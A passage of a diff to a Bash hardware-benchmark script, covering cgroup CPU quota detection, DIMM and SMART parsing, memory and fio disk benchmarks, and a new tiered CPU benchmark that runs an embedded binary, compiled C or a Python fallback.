+    [[ -n "$_cgq_sub" && -d "/sys/fs/cgroup${_cgq_sub%/}" ]] && _cgq_walk="/sys/fs/cgroup${_cgq_sub%/}"
+    [[ -z "$_cgq_walk" && -d /sys/fs/cgroup ]] && _cgq_walk="/sys/fs/cgroup"
+    while [[ "$_cgq_walk" == /sys/fs/cgroup* ]]; do
+        if [[ -r "$_cgq_walk/cpu.max" ]]; then
+            local cmax cper
+            read -r cmax cper <"$_cgq_walk/cpu.max" 2>/dev/null || true
+            if [[ "$cmax" =~ ^[0-9]+$ && "$cper" =~ ^[0-9]+$ ]] && ((cper > 0)); then
+                _min_q_vcpu=$(LC_ALL=C awk -v q="$cmax" -v p="$cper" -v cur="$_min_q_vcpu" 'BEGIN {
+                    v = q / p; if (cur == "" || v < cur + 0) printf "%.4f", v; else printf "%s", cur
+                }')
+            fi
         fi
-    elif [[ -r /sys/fs/cgroup/cpu/cpu.cfs_quota_us ]]; then
-        local cq cp
-        cq=$(cat /sys/fs/cgroup/cpu/cpu.cfs_quota_us 2>/dev/null || echo -1)
-        cp=$(cat /sys/fs/cgroup/cpu/cpu.cfs_period_us 2>/dev/null || echo 100000)
-        if [[ "$cq" =~ ^[0-9]+$ ]] && ((cq > 0 && cp > 0)); then
-            cg_quota=$(awk -v q="$cq" -v p="$cp" 'BEGIN { printf "%.2f vCPU", q / p }')
+        [[ "$_cgq_walk" == "/sys/fs/cgroup" ]] && break
+        _cgq_walk="${_cgq_walk%/*}"
+    done
+    if [[ -n "$_min_q_vcpu" ]]; then
+        cg_quota=$(LC_ALL=C awk -v v="$_min_q_vcpu" 'BEGIN { printf "%.2f vCPU", v + 0 }')
+    else
+        local _c1_cpu="/sys/fs/cgroup/cpu"
+        [[ -n "$_cgq1_sub" && -r "/sys/fs/cgroup/cpu${_cgq1_sub%/}/cpu.cfs_quota_us" ]] && _c1_cpu="/sys/fs/cgroup/cpu${_cgq1_sub%/}"
+        if [[ -r "$_c1_cpu/cpu.cfs_quota_us" ]]; then
+            local cq cp
+            cq=$(cat "$_c1_cpu/cpu.cfs_quota_us" 2>/dev/null || echo -1)
+            cp=$(cat "$_c1_cpu/cpu.cfs_period_us" 2>/dev/null || echo 100000)
+            if [[ "$cq" =~ ^[0-9]+$ ]] && ((cq > 0 && cp > 0)); then
+                cg_quota=$(LC_ALL=C awk -v q="$cq" -v p="$cp" 'BEGIN { printf "%.2f vCPU", q / p }')
+            fi
         fi
     fi
 
@@ -4354,7 +6996,19 @@ collect_dimm_topology() {
         dmi_mem=$(LC_ALL=C dmidecode -t 16,17 2>/dev/null || true)
         if [[ -n "$dmi_mem" ]]; then
             local raw_ecc
-            raw_ecc=$(awk -F: '/Error Correction Type:/ {gsub(/^[ \t]+|[ \t]+$/, "", $2); if ($2 != "" && $2 != "Unknown") {print $2; exit}}' <<<"$dmi_mem")
+            raw_ecc=$(awk '
+                function trim(s) { gsub(/^[ \t\r\n]+|[ \t\r\n]+$/, "", s); return s }
+                /^Physical Memory Array$/ { in_arr = 1; use = ""; ecc = ""; next }
+                /^Handle / && in_arr {
+                    if (tolower(use) == "system memory" && ecc != "" && tolower(ecc) != "unknown") { print ecc; exit }
+                    in_arr = 0
+                }
+                in_arr && /^[ \t]*Use:/ { use = trim(substr($0, index($0, ":") + 1)) }
+                in_arr && /^[ \t]*Error Correction Type:/ { ecc = trim(substr($0, index($0, ":") + 1)) }
+                END {
+                    if (in_arr && tolower(use) == "system memory" && ecc != "" && tolower(ecc) != "unknown") print ecc
+                }
+            ' <<<"$dmi_mem")
             [[ -n "$raw_ecc" ]] && ecc_type="$raw_ecc"
 
             IFS='|' read -r slots_used slots_total channels_used freq_note dimm_summary < <(awk -v lang="$LANG_CODE" '
@@ -4385,15 +7039,18 @@ collect_dimm_topology() {
                 v = trim(substr($0, index($0, ":") + 1))
                 if (tolower(v) !~ /^(unknown|not specified|no dimm|empty|0000|to be filled)/) mfg = v
             }
-            function chan_key(l, b,   s, k) {
-                s = toupper(l " " b)
-                if (match(s, /CHANNEL[ _-]*[A-P0-9]/)) return substr(s, RSTART, RLENGTH)
-                if (match(s, /CH[ _-]*[A-P0-9]/)) return substr(s, RSTART, RLENGTH)
-                if (match(s, /DIMM[ _-]*[A-P]/)) return substr(s, RSTART, RLENGTH)
-                if (match(s, /[A-H][0-9]$/)) return substr(s, RSTART, 1)
+            function chan_key(l, b,   s, sock, ch) {
+                s = toupper(trim(l) " " trim(b))
+                sock = ""
+                if (match(s, /(CPU|PROC|P|SOCKET|NODE)[ _-]*[0-9]+/)) sock = substr(s, RSTART, RLENGTH) ":"
+                if (match(s, /CHANNEL[ _-]*([0-9]+|[A-P])/)) return sock substr(s, RSTART, RLENGTH)
+                if (match(s, /CH[ _-]*([0-9]+|[A-P])/)) return sock substr(s, RSTART, RLENGTH)
+                if (match(s, /DIMM[ _-]*[A-P][0-9]*/)) return sock substr(s, RSTART, RLENGTH)
+                if (match(toupper(trim(l)), /^[A-H][0-9]+$/)) return sock substr(toupper(trim(l)), 1, 2)
                 return ""
             }
             function flush_dev(   spec, eff_spd, rn, cn, ck) {
+                if (tolower(tp) ~ /flash/) return
                 tot++
                 if (sz == "" || tolower(sz) ~ /^(no module|none|empty|not installed)/) return
                 used++
@@ -4496,10 +7153,13 @@ parse_smartctl_text() {
             if (extra == "") extra = "SATA " sata_spd
         }
     }
+    /SMART support is:[ \t]*Disabled|SMART Disabled\./ {
+        if (health == "") health = "DISABLED"
+    }
     /SMART overall-health self-assessment test result:|SMART Health Status:/ {
         u = toupper($0)
         if (u ~ /PASSED|OK/) health = "PASSED"
-        else if (u ~ /FAILED/) health = "FAILED"
+        else if (u ~ /FAILED|FAILURE/) health = "FAILED"
     }
     # NVMe fields
     is_nvme && /^Temperature:/ {
@@ -4601,14 +7261,19 @@ parse_smartctl_text() {
         }
         # SATA SSD Remaining Life % (Normalized VALUE vs RAW vendor awareness!)
         else if (id == 233 && tolower(aname) ~ /wearout|life/) {
-            if (val_norm >= 1 && val_norm <= 100) life = val_norm
+            if (val_norm >= 0 && val_norm <= 100) life = val_norm
         }
-        else if ((id == 169 || id == 202 || id == 231) && life == "") {
-            if (raw_num >= 1 && raw_num <= 100 && tolower(aname) ~ /remain|life/) life = raw_num
-            else if (val_norm >= 1 && val_norm <= 100) life = val_norm
+        else if (id == 202 && life == "") {
+            # Micron/Crucial ID 202 RAW counts % used while VALUE counts % remaining!
+            if (val_norm >= 0 && val_norm <= 100) life = val_norm
+            else if (raw_num >= 0 && raw_num <= 100) life = 100 - raw_num
+        }
+        else if ((id == 169 || id == 231) && life == "") {
+            if (raw_num >= 0 && raw_num <= 100 && tolower(aname) ~ /remain|life/) life = raw_num
+            else if (val_norm >= 0 && val_norm <= 100) life = val_norm
         }
         else if ((id == 173 || id == 177) && life == "" && tolower(aname) ~ /wear/) {
-            if (val_norm >= 1 && val_norm <= 100) life = val_norm
+            if (val_norm >= 0 && val_norm <= 100) life = val_norm
         }
         # SATA SSD Host Writes / Reads (32MiB Intel vs GiB vs 512B LBA)
         if (id == 241 || id == 225 || id == 246) {
@@ -4753,10 +7418,13 @@ collect_disks_smart() {
 
         if [[ -n "$smart_bin" && $(id -u) -eq 0 && ! "$pre_media" =~ ^(VirtIO|VirtIO-SCSI|vDisk)$ ]]; then
             local s_txt
+            # Strictly read-only SMART query (never mutate drive SMART enablement via -s on)
             s_txt=$("$smart_bin" -a "$dev" 2>/dev/null || true)
-            # OVH and several bare-metal providers ship drives with ATA SMART Disabled by default; enable it cleanly
-            if [[ -n "$s_txt" ]] && grep -qiE 'SMART support is:[[:space:]]*Disabled|SMART Disabled\. Use option -s' <<<"$s_txt"; then
-                s_txt=$("$smart_bin" -s on -a "$dev" 2>/dev/null || printf '%s' "$s_txt")
+            # Skip hardware RAID logical volumes on bare-metal when physical member drives are scanned below
+            if [[ -n "$s_txt" && $is_dedicated -eq 1 ]] && grep -qiE 'LOGICAL VOLUME|VIRTUAL DRIVE|PERC H[0-9]|MR9[0-9]{3}' <<<"$s_txt"; then
+                if "$smart_bin" --scan-open 2>/dev/null | grep -qE '(megaraid|cciss|sat\+megaraid|aacraid|areca),'; then
+                    continue
+                fi
             fi
             # Skip pure virtual QEMU/VirtIO/VMware/Hyper-V/VBox/GCP/OCI block stubs or hardware RAID logical volumes
             if [[ -n "$s_txt" ]] && ! grep -qiE 'QEMU|VirtIO|VBOX HARDDISK|VirtualBox|VMware|Virtual [SD]|Virtual disk|Msft|PersistentDisk|BlockVolume|Xen|Bochs|LOGICAL VOLUME|VIRTUAL DRIVE|PERC H[0-9]|MR9[0-9]{3}' <<<"$s_txt"; then
@@ -4812,17 +7480,23 @@ collect_disks_smart() {
 # ==============================================================================
 run_memory_benchmark() {
     local avail_kb="$1" out_file="$2"
-    local live_av=0
+    local live_av=-1
     IFS='|' read -r _ live_av _ _ <<<"$(read_live_mem_kb)"
-    ((live_av > 0)) && avail_kb=$live_av
+    ((live_av >= 0)) && avail_kb=$live_av
+
+    # Skip cleanly when available RAM is below minimum 2x16 MiB dual-buffer + process headroom (<44 MiB)
+    if [[ "$avail_kb" =~ ^-?[0-9]+$ ]] && ((avail_kb >= 0 && avail_kb < 45056)); then
+        printf 'status=low_memory_skip\n' >"$out_file"
+        return 0
+    fi
 
     # Adaptive physical RAM working set (2 buffers = 2 * mb total RAM touched; penetrates large L3 caches & KSM/Zswap)
     local mb=128
-    if ((avail_kb > 0 && avail_kb < 131072)); then
+    if ((avail_kb >= 0 && avail_kb < 131072)); then
         mb=16
-    elif ((avail_kb > 0 && avail_kb < 262144)); then
+    elif ((avail_kb >= 0 && avail_kb < 262144)); then
         mb=32
-    elif ((avail_kb > 0 && avail_kb < 524288)); then
+    elif ((avail_kb >= 0 && avail_kb < 524288)); then
         mb=64
     elif ((avail_kb >= 8388608)); then
         mb=1024
@@ -4893,11 +7567,11 @@ int main(int c,char**v){
     do{volatile uint64_t*q=a;uint64_t x=0x123456789ABCDEF0ULL+p*0x9E3779B97F4A7C15ULL;for(size_t i=0;i<w;i+=4){uint64_t m=x^(uint64_t)i;q[i]=m;q[i+1]=~m;q[i+2]=m+0x55AA55AA55AA55AAULL;q[i+3]=m^0xAA55AA55AA55AA55ULL;}p++;dt=now_ns()-t0;}while(dt<650000000ULL&&p<64);
     double wm=(mb*p*1e9)/(dt?dt:1);
     t0=now_ns();p=0;volatile uint64_t sk=0;
-    do{uint64_t s0=0,s1=0,s2=0,s3=0;for(size_t i=0;i<w;i+=4){s0+=a[i];s1+=a[i+1];s2+=a[i+2];s3+=a[i+3];}sk^=(s0+s1+s2+s3);p++;dt=now_ns()-t0;}while(dt<650000000ULL&&p<64);
+    do{const uint64_t*rs=(p&1)?d:a;uint64_t s0=0,s1=0,s2=0,s3=0;for(size_t i=0;i<w;i+=4){s0+=rs[i];s1+=rs[i+1];s2+=rs[i+2];s3+=rs[i+3];}sk^=(s0+s1+s2+s3);p++;dt=now_ns()-t0;}while(dt<650000000ULL&&p<64);
     double rm=(mb*p*1e9)/(dt?dt:1);
     t0=now_ns();p=0;
     do{memcpy(d,a,b);a[p%w]^=sk;p++;dt=now_ns()-t0;}while(dt<650000000ULL&&p<64);
-    double cm=(mb*p*1e9)/(dt?dt:1);
+    double cm=(mb*2.0*p*1e9)/(dt?dt:1);
     size_t dmb=(mb>=256?256:(mb>=128?128:(mb>=64?64:mb))),l3mb=mb>=8?8:mb,nn=(dmb*1048576ULL)/64;
     uint32_t*pm=malloc(nn*4);
     double l1=chase(a,pm,16384ULL,16000000ULL,&sk);
@@ -4958,7 +7632,9 @@ wm = (mb * p) / max(time.monotonic() - t0, 1e-6)
 t0 = time.monotonic(); p = 0
 while time.monotonic() - t0 < 0.6 and p < 64:
     ctypes.memmove(pb, pa, sz); p += 1
-cm = (mb * p) / max(time.monotonic() - t0, 1e-6)
+dt_c = max(time.monotonic() - t0, 1e-6)
+rm = (mb * p) / dt_c
+cm = (mb * 2.0 * p) / dt_c
 jt = []
 for k in range(304):
     s = time.monotonic_ns()
@@ -4969,7 +7645,7 @@ for k in range(304):
 jt.sort()
 p50 = jt[len(jt)//2] if jt else 0.0
 p99 = jt[(len(jt)*99)//100] if jt else 0.0
-print(f"{wm:.1f}|{cm * 1.15:.1f}|{cm:.1f}|0.0|0.0|0.0|0.0|{p50:.1f}|{p99:.1f}")
+print(f"{wm:.1f}|{rm:.1f}|{cm:.1f}|0.0|0.0|0.0|0.0|{p50:.1f}|{p99:.1f}")
 PYEOF
         )
         [[ "$res" == *"|"* ]] && method="python3-ctypes" || res=""
@@ -5000,20 +7676,18 @@ inspect_block_queue_features() {
     local part_dev="$1"
     local pk="" bname="" trim_ok=-1 sched=""
     if [[ "$part_dev" == /dev/* ]] && command -v lsblk >/dev/null 2>&1; then
-        pk=$(lsblk -ndo PKNAME "$part_dev" 2>/dev/null | head -n 1 || true)
+        pk=$(lsblk -ndo PKNAME -s "$part_dev" 2>/dev/null | awk 'NF {last=$1} END {print last}' || true)
+        [[ -z "$pk" ]] && pk=$(lsblk -ndo PKNAME "$part_dev" 2>/dev/null | head -n 1 || true)
     fi
-    if [[ -z "$pk" && "$part_dev" == /dev/* ]]; then
-        bname="${part_dev#/dev/}"
-        if [[ "$bname" =~ ^(nvme[0-9]+n[0-9]+)p[0-9]+$ ]]; then
+    [[ -z "$pk" && "$part_dev" == /dev/* ]] && pk="${part_dev#/dev/}"
+    if [[ -n "$pk" && ! -d "/sys/block/$pk/queue" ]]; then
+        if [[ "$pk" =~ ^(nvme[0-9]+n[0-9]+)p[0-9]+$ ]]; then
             pk="${BASH_REMATCH[1]}"
-        elif [[ "$bname" =~ ^([a-z]+)([0-9]+)$ && "${BASH_REMATCH[1]}" != "md" && "${BASH_REMATCH[1]}" != "dm" ]]; then
+        elif [[ "$pk" =~ ^(mmcblk[0-9]+)p[0-9]+$ ]]; then
             pk="${BASH_REMATCH[1]}"
-        else
-            pk="$bname"
+        elif [[ "$pk" =~ ^([a-z]+)([0-9]+)$ && "${BASH_REMATCH[1]}" != "md" && "${BASH_REMATCH[1]}" != "dm" ]]; then
+            pk="${BASH_REMATCH[1]}"
         fi
-    fi
-    if [[ -n "$pk" && ! -d "/sys/block/$pk/queue" && -d "/sys/block/$bname/queue" ]]; then
-        pk="$bname"
     fi
     if [[ -n "$pk" && -d "/sys/block/$pk" ]]; then
         local qdir="/sys/block/$pk/queue"
@@ -5323,7 +7997,7 @@ run_fio_single_target() {
 
         local io_eng="libaio"
         local qd_mix=16 qd_seq=8
-        if ((live_fio_av > 0 && live_fio_av < 262144)); then
+        if ((live_fio_av >= 0 && live_fio_av < 262144)); then
             qd_mix=4; qd_seq=2
         fi
         if ! "$fio_bin" --enghelp 2>/dev/null | grep -qw "libaio"; then
@@ -5354,6 +8028,28 @@ run_fio_single_target() {
                 probe_w_kbs=$(jq -r '(.jobs[0].write.bw // 0)' <<<"$probe_out" 2>/dev/null || echo 0)
             fi
         fi
+        # Fallback from libaio -> psync when container seccomp blocks io_setup or host aio-max-nr is exhausted
+        if ! LC_ALL=C awk -v k="${probe_w_kbs:-0}" 'BEGIN { exit !(k + 0 > 0) }' && [[ "$io_eng" == "libaio" ]]; then
+            io_eng="psync"; qd_mix=1; qd_seq=1; direct_flag=1
+            rm -f "$tf" 2>/dev/null || true
+            : >"$tf" 2>/dev/null || true
+            [[ "$part_fs" == "btrfs" ]] && command -v chattr >/dev/null 2>&1 && chattr +C "$tf" 2>/dev/null || true
+            probe_out=$( (echo 600 >/proc/self/oom_score_adj 2>/dev/null || true; HOME="$WORK_ROOT/home" exec "$fio_bin" \
+                --name=preprobe --filename="$tf" --ioengine=psync --rw=write --bs=1m --iodepth=1 \
+                --size="${probe_mb}M" --runtime=1 --time_based --end_fsync=1 --direct=1 \
+                --output-format=json) 2>/dev/null || true )
+            [[ -n "$probe_out" && "$probe_out" == *"\"jobs\""* ]] && probe_w_kbs=$(jq -r '(.jobs[0].write.bw // 0)' <<<"$probe_out" 2>/dev/null || echo 0)
+            if ! LC_ALL=C awk -v k="${probe_w_kbs:-0}" 'BEGIN { exit !(k + 0 > 0) }'; then
+                direct_flag=0
+                rm -f "$tf" 2>/dev/null || true
+                : >"$tf" 2>/dev/null || true
+                probe_out=$( (echo 600 >/proc/self/oom_score_adj 2>/dev/null || true; HOME="$WORK_ROOT/home" exec "$fio_bin" \
+                    --name=preprobe --filename="$tf" --ioengine=psync --rw=write --bs=1m --iodepth=1 \
+                    --size="${probe_mb}M" --runtime=1 --time_based --end_fsync=1 --direct=0 \
+                    --output-format=json) 2>/dev/null || true )
+                [[ -n "$probe_out" && "$probe_out" == *"\"jobs\""* ]] && probe_w_kbs=$(jq -r '(.jobs[0].write.bw // 0)' <<<"$probe_out" 2>/dev/null || echo 0)
+            fi
+        fi
         probe_w_mbs=$(LC_ALL=C awk -v k="${probe_w_kbs:-0}" 'BEGIN { printf "%.1f", (k + 0) / 1024.0 }')
         rm -f "$tf" 2>/dev/null || true
 
@@ -5375,6 +8071,9 @@ run_fio_single_target() {
         local fio_ok=0 burst_qos=0 burst_peak="" burst_floor=""
         {
             printf 'engine=fio\n'
+            printf 'io_eng=%s\n' "$io_eng"
+            printf 'qd_mix=%s\n' "$qd_mix"
+            printf 'qd_seq=%s\n' "$qd_seq"
             printf 'partition=%s\n' "$part_dev"
             printf 'disk_group=%s\n' "$grp_key"
             printf 'media_tag=%s\n' "$media_tag"
@@ -5419,7 +8118,7 @@ run_fio_single_target() {
                         ((.read.clat_ns.mean // .read.lat_ns.mean // 0) / 1000.0),
                         (.write.bw // 0),
                         (.write.iops // 0),
-                        (((.write.clat_ns.mean // .write.lat_ns.mean // 0) + (.sync.lat_ns.mean // 0)) / 1000.0),
+                        ((.write.clat_ns.mean // .write.lat_ns.mean // 0) / 1000.0),
                         ((.read.iops_max // 0) + (.write.iops_max // 0)),
                         ((.read.iops_min // 0) + (.write.iops_min // 0)),
                         ((.read.iops_samples // 0) + (.write.iops_samples // 0))
@@ -5752,6 +8451,254 @@ _setup_ephemeral_gb5_swap() {
     return 1
 }
 
+# ==============================================================================
+# Multi-Core CPU Deep Benchmark (C11/SSA Compiler, LZ77 Dict Codec, SIMD FMA,
+# AES-256-GCM, NUMA STREAM Triad & Core-to-Core CAS Latency Topology)
+# Cascade: Embedded freestanding x86_64 ELF -> cc/gcc/clang C99 -> python3 MP
+# ==============================================================================
+run_cpu_deep_benchmark() {
+    local avail_mem_kb="$1" is_dedicated="$2" out_file="$3"
+    local live_av=-1 avail_mb=256
+    IFS='|' read -r _ live_av _ _ <<<"$(read_live_mem_kb)"
+    ((live_av >= 0)) && avail_mem_kb=$live_av
+    if [[ "$avail_mem_kb" =~ ^-?[0-9]+$ ]] && ((avail_mem_kb >= 0)); then
+        avail_mb=$((avail_mem_kb / 1024))
+        if ((avail_mb < 32)); then
+            printf 'status=low_memory_skip\n' >"$out_file"
+            return 0
+        fi
+    fi
+
+    local stat_t0="" cg_th0=0 th_ev0=0
+    [[ -r /proc/stat ]] && stat_t0=$(awk '/^cpu / {print $2,$3,$4,$5,$6,$7,$8,$9; exit}' /proc/stat 2>/dev/null || true)
+    cg_th0=$(read_cgroup_throttled_count)
+    th_ev0=$(read_thermal_throttle_events)
+
+    local mon_log="$WORK_ROOT/cpuprobe_mon.kv"
+    (
+        local mx_t=0 mx_w="0.0" mhz_sum=0 mhz_n=0 tick=0
+        local prev_e="" prev_up="" prev_up_chk="" cur_t cur_e cur_up cur_mhz
+        prev_e=$(read_rapl_pkg_energy_uj)
+        [[ -r /proc/uptime ]] && prev_up=$(awk '{print $1}' /proc/uptime 2>/dev/null || true)
+        while true; do
+            sleep 0.5 2>/dev/null || sleep 1
+            tick=$((tick + 1))
+            cur_t=$(read_cpu_temp_c)
+            [[ "$cur_t" =~ ^[0-9]+$ ]] && ((cur_t > mx_t)) && mx_t=$cur_t
+
+            # Sample all-core sustained MHz after initial ~3.5s 1T phase enters NT + 5s FMA burn
+            if ((tick >= 7)); then
+                cur_mhz=$(read_avg_cpu_mhz)
+                if [[ "$cur_mhz" =~ ^[0-9]+$ ]] && ((cur_mhz >= 200)); then
+                    mhz_sum=$((mhz_sum + cur_mhz))
+                    mhz_n=$((mhz_n + 1))
+                fi
+            fi
+
+            cur_e=$(read_rapl_pkg_energy_uj)
+            [[ -r /proc/uptime ]] && prev_up_chk=$(awk '{print $1}' /proc/uptime 2>/dev/null || true) || prev_up_chk=""
+            cur_up="$prev_up_chk"
+            if [[ -n "$prev_e" && -n "$cur_e" && -n "$prev_up" && -n "$cur_up" ]]; then
+                mx_w=$(LC_ALL=C awk -v e0="$prev_e" -v e1="$cur_e" -v t0="$prev_up" -v t1="$cur_up" -v old="$mx_w" 'BEGIN {
+                    dt = t1 - t0
+                    de = e1 - e0
+                    if (dt >= 0.35 && de > 0) {
+                        w = de / (dt * 1000000.0)
+                        if (w > 1.0 && w < 1500.0 && w > old + 0) { printf "%.1f", w; exit }
+                    }
+                    printf "%s", old
+                }')
+            fi
+            prev_e="$cur_e"
+            prev_up="$cur_up"
+
+            {
+                ((mx_t > 0)) && printf 'peak_temp=%d\n' "$mx_t"
+                LC_ALL=C awk -v w="$mx_w" 'BEGIN { if (w + 0 > 1.0) printf "peak_watts=%.1f\n", w + 0 }'
+                ((mhz_n > 0)) && printf 'load_avg_mhz=%d\n' "$((mhz_sum / mhz_n))"
+            } >"${mon_log}.tmp" && mv "${mon_log}.tmp" "$mon_log" 2>/dev/null || true
+        done
+    ) &
+    local mon_pid=$!
+    GB5_MON_PID="$mon_pid"
+
+    local raw_kv="$WORK_ROOT/cpuprobe_raw.kv"
+    : >"$raw_kv"
+    local engine="" arch
+    arch=$(detect_host_arch)
+
+    # Tier 1: Embedded zero-dependency freestanding Linux x86_64 static ELF
+    if [[ "$arch" == "x86_64" && "$(uname -s)" == "Linux" ]]; then
+        local cbin="$BIN_ROOT/cpuprobe_x64"
+        printf '%s' "$CPUPROBE_X86_64_GZ_B64" | tr -d ' \n\r' | base64 -d 2>/dev/null | gzip -dc >"$cbin" 2>/dev/null || true
+        chmod +x "$cbin" 2>/dev/null || true
+        if [[ -x "$cbin" ]]; then
+            (echo 600 >/proc/self/oom_score_adj 2>/dev/null || true; exec "$cbin" "$avail_mb" "$is_dedicated" "$SKIP_MEMBENCH") >"$raw_kv" 2>/dev/null || true
+            if [[ "$(kv_get "$raw_kv" "status")" == "ok" ]]; then
+                engine="native-elf"
+            else
+                : >"$raw_kv"
+            fi
+        fi
+        rm -f "$cbin" 2>/dev/null || true
+    fi
+
+    # Tier 2: Amalgamated portable C99 compiled on-the-fly via gcc/cc/clang (aarch64, riscv64, armv7, etc.)
+    if [[ -z "$engine" ]] && { command -v gcc >/dev/null 2>&1 || command -v clang >/dev/null 2>&1 || command -v cc >/dev/null 2>&1; }; then
+        local cc_bin="cc"
+        command -v clang >/dev/null 2>&1 && cc_bin="clang"
+        command -v gcc >/dev/null 2>&1 && cc_bin="gcc"
+        local csrc="$WORK_ROOT/cpuprobe_amalg.c" cbin="$BIN_ROOT/cpuprobe_cc"
+        printf '%s' "$CPUPROBE_CSRC_GZ_B64" | tr -d ' \n\r' | base64 -d 2>/dev/null | gzip -dc >"$csrc" 2>/dev/null || true
+        if [[ -s "$csrc" ]] && "$cc_bin" -O3 "$csrc" -o "$cbin" 2>/dev/null && [[ -x "$cbin" ]]; then
+            (echo 600 >/proc/self/oom_score_adj 2>/dev/null || true; exec "$cbin" "$avail_mb" "$is_dedicated" "$SKIP_MEMBENCH") >"$raw_kv" 2>/dev/null || true
+            if [[ "$(kv_get "$raw_kv" "status")" == "ok" ]]; then
+                engine="native-cc"
+            else
+                : >"$raw_kv"
+            fi
+        fi
+        rm -f "$csrc" "$cbin" 2>/dev/null || true
+    fi
+
+    # Tier 3: Python3 multiprocessing fallback for stripped non-x86 containers without C compiler
+    if [[ -z "$engine" ]] && command -v python3 >/dev/null 2>&1; then
+        (echo 600 >/proc/self/oom_score_adj 2>/dev/null || true; exec python3 -B - "$avail_mb" 2>/dev/null <<'PYEOF'
+import ast, hashlib, multiprocessing, os, sys, time, zlib
+
+avail_mb = int(sys.argv[1]) if len(sys.argv) > 1 else 256
+SRC = ("def f(a, b, n):\n"
+       "    s = a ^ b\n"
+       "    for i in range(32):\n"
+       "        s = ((s * 5) + i) ^ (s >> 3)\n"
+       "    return s\n") * 40
+LINES = SRC.count("\n")
+BLOB = (SRC.encode("utf-8") * 128)[:262144]
+
+def w_compile(dur):
+    t0 = time.monotonic(); n = 0
+    while time.monotonic() - t0 < dur:
+        compile(ast.parse(SRC), "<bench>", "exec"); n += LINES
+    return n, max(time.monotonic() - t0, 1e-6)
+
+def w_lz(dur):
+    t0 = time.monotonic(); b = 0
+    while time.monotonic() - t0 < dur:
+        c = zlib.compress(BLOB, 3); d = zlib.decompress(c); b += len(BLOB) + len(d)
+    return b, max(time.monotonic() - t0, 1e-6)
+
+def w_aes(dur):
+    t0 = time.monotonic(); b = 0
+    while time.monotonic() - t0 < dur:
+        hashlib.sha256(BLOB).digest(); b += len(BLOB)
+    return b, max(time.monotonic() - t0, 1e-6)
+
+def w_fma(dur):
+    t0 = time.monotonic(); fl = 0; x = 1.0001; y = 0.9999; acc = 0.5
+    while time.monotonic() - t0 < dur:
+        for _ in range(4000):
+            acc = acc * x + y; acc = acc * y + x
+        fl += 16000
+    return fl, max(time.monotonic() - t0, 1e-6)
+
+try:
+    aff_n = len(os.sched_getaffinity(0))
+except Exception:
+    aff_n = os.cpu_count() or 1
+max_by_ram = max(1, (avail_mb - 16) // 16)
+nc = max(1, min(aff_n, max_by_ram))
+
+c1_l, c1_t = w_compile(0.6)
+z1_b, z1_t = w_lz(0.6)
+a1_b, a1_t = w_aes(0.5)
+f1_f, f1_t = w_fma(0.5)
+c1 = (c1_l / 1000.0) / c1_t
+z1 = (z1_b / 1048576.0) / z1_t
+a1 = (a1_b / 1048576.0) / a1_t
+f1 = (f1_f / 1e9) / f1_t
+
+win_rates = []
+if nc > 1:
+    with multiprocessing.Pool(nc) as pool:
+        t0 = time.monotonic(); cn = (sum(r[0] for r in pool.map(w_compile, [0.9]*nc)) / 1000.0) / max(time.monotonic()-t0, 1e-6)
+        t0 = time.monotonic(); zn = (sum(r[0] for r in pool.map(w_lz, [0.9]*nc)) / 1048576.0) / max(time.monotonic()-t0, 1e-6)
+        t0 = time.monotonic(); an = (sum(r[0] for r in pool.map(w_aes, [0.8]*nc)) / 1048576.0) / max(time.monotonic()-t0, 1e-6)
+        tot_fl = 0; t_fma0 = time.monotonic()
+        for _ in range(6):
+            wt0 = time.monotonic()
+            wfl = sum(r[0] for r in pool.map(w_fma, [0.4]*nc))
+            wdt = max(time.monotonic() - wt0, 1e-6)
+            tot_fl += wfl
+            win_rates.append((wfl / 1e9) / wdt)
+        fn = (tot_fl / 1e9) / max(time.monotonic() - t_fma0, 1e-6)
+else:
+    cn, zn, an = c1, z1, a1
+    tot_fl = 0; t_fma0 = time.monotonic()
+    for _ in range(6):
+        wfl, wdt = w_fma(0.4)
+        tot_fl += wfl
+        win_rates.append((wfl / 1e9) / wdt)
+    fn = (tot_fl / 1e9) / max(time.monotonic() - t_fma0, 1e-6)
+
+f_peak = max(win_rates[:2]) if len(win_rates) >= 2 else fn
+f_tail = (sum(win_rates[-2:]) / 2.0) if len(win_rates) >= 2 else fn
+f_sust = min(100.0, max(1.0, (f_tail * 100.0 / f_peak))) if f_peak > 0 else 100.0
+
+print("status=ok")
+print(f"threads={nc}")
+print("fma_isa=Py-FP")
+print("aes_isa=SHA256")
+print(f"compile_1t_klocs={c1:.1f}")
+print(f"compile_nt_klocs={cn:.1f}")
+print(f"lz_1t_mbs={z1:.1f}")
+print(f"lz_nt_mbs={zn:.1f}")
+print(f"fma_1t_gflops={f1:.1f}")
+print(f"fma_nt_gflops={fn:.1f}")
+print(f"fma_peak_gflops={f_peak:.1f}")
+print(f"fma_sust_pct={f_sust:.1f}")
+print(f"aes_1t_mbs={a1:.1f}")
+print(f"aes_nt_mbs={an:.1f}")
+PYEOF
+        ) >"$raw_kv" 2>/dev/null || true
+        [[ "$(kv_get "$raw_kv" "status")" == "ok" ]] && engine="python3-mp" || : >"$raw_kv"
+    fi
+
+    kill "$mon_pid" 2>/dev/null || true
+    wait "$mon_pid" 2>/dev/null || true
+    GB5_MON_PID=""
+
+    local stat_t1="" cg_th1=0 th_ev1=0 load_steal="" cg_th_delta=0 th_ev_delta=0
+    [[ -r /proc/stat ]] && stat_t1=$(awk '/^cpu / {print $2,$3,$4,$5,$6,$7,$8,$9; exit}' /proc/stat 2>/dev/null || true)
+    [[ -n "$stat_t0" && -n "$stat_t1" ]] && load_steal=$(calc_steal_delta "$stat_t0" "$stat_t1")
+    cg_th1=$(read_cgroup_throttled_count)
+    th_ev1=$(read_thermal_throttle_events)
+    ((cg_th1 > cg_th0)) && cg_th_delta=$((cg_th1 - cg_th0))
+    ((th_ev1 > th_ev0)) && th_ev_delta=$((th_ev1 - th_ev0))
+
+    local peak_temp="" peak_watts="" load_avg_mhz=""
+    if [[ -f "$mon_log" ]]; then
+        peak_temp=$(kv_get "$mon_log" "peak_temp")
+        peak_watts=$(kv_get "$mon_log" "peak_watts")
+        load_avg_mhz=$(kv_get "$mon_log" "load_avg_mhz")
+    fi
+
+    if [[ -n "$engine" ]]; then
+        {
+            printf 'engine=%s\n' "$engine"
+            cat "$raw_kv"
+            printf 'peak_temp=%s\n' "$peak_temp"
+            printf 'peak_watts=%s\n' "$peak_watts"
+            printf 'load_avg_mhz=%s\n' "$load_avg_mhz"
+            printf 'load_steal_pct=%s\n' "$load_steal"
+            printf 'cg_throttled_delta=%d\n' "$cg_th_delta"
